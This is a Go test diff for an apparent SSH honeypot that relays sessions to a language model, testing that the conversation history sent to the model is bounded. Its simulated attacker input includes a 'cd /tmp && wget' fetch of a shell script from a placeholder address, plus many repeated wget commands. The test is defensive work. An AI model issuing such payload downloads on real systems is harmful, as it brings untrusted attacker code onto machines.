@@ -3,9 +3,11 @@ package SSH
 import (
 	"context"
 	"encoding/json"
+	"fmt"
 	"net/http"
 	"net/http/httptest"
 	"regexp"
+	"strings"
 	"sync/atomic"
 	"testing"
 	"time"
@@ -117,6 +119,54 @@ func TestRawCommand_WithoutRule(t *testing.T) {
 		}
 	}
 	assert.Zero(t, calls.Load())
+}
+
+// However long the history is, the model gets a small part of it. All of it stays
+// in the store.
+func TestHistory_Bounded(t *testing.T) {
+	requests := make(chan []plugins.Message, 8)
+	model := httptest.NewServer(http.HandlerFunc(func(w http.ResponseWriter, r *http.Request) {
+		var request plugins.Request
+		_ = json.NewDecoder(r.Body).Decode(&request)
+		requests <- request.Messages
+		_ = json.NewEncoder(w).Encode(plugins.Response{Message: plugins.Message{Role: "assistant", Content: "model-answer"}})
+	}))
+	defer model.Close()
+	svc, _ := shellWith(t, "^(.+)$", "")
+	svc.Plugin.Host = model.URL + "/api/chat"
+
+	const key, entries = "SSH10.0.0.1 root", 9000
+	for _, tt := range []struct {
+		session *statusSession
+		want    string
+		added   int
+	}{
+		{&statusSession{mockSession: mockSession{user: "root", rawCmd: "ls -la"}}, "ls -la", 2},
+		{&statusSession{mockSession: mockSession{user: "root", readBuf: []byte("cd /tmp && wget http://192.0.2.10/a.sh\rls -la\rexit\r")}}, "cd /tmp\nls -la", 4},
+	} {
+		store := historystore.NewHistoryStore()
+		for i := range entries / 2 {
+			command := fmt.Sprintf("wget http://192.0.2.10/%d http://192.0.2.11/%d http://192.0.2.12/%d", i, i, i)
+			if i%2 == 0 {
+				command = "echo " + strings.Repeat("long ", 500)
+			}
+			store.Append(key, plugins.Message{Role: "user", Content: command}, plugins.Message{Role: "assistant", Content: "done"})
+		}
+		started := time.Now()
+		handleSession(tt.session, svc, &mockTracer{}, store, nil, nil)
+		assert.Less(t, time.Since(started), 15*time.Second)
+		require.Len(t, requests, 1)
+		got, size := <-requests, 0
+		for _, m := range got[1:] {
+			size += len(m.Content)
+			assert.NotContains(t, m.Content, "wget")
+			assert.NotContains(t, m.Content, "192.0.2.")
+		}
+		assert.LessOrEqual(t, len(got), 104, "with the start of the conversation and the command")
+		assert.LessOrEqual(t, size, 65<<10)
+		assert.Equal(t, tt.want, got[len(got)-1].Content)
+		assert.Len(t, store.Query(key), entries+tt.added)
+	}
 }
 
 // The URLs of a chain are recorded as before.
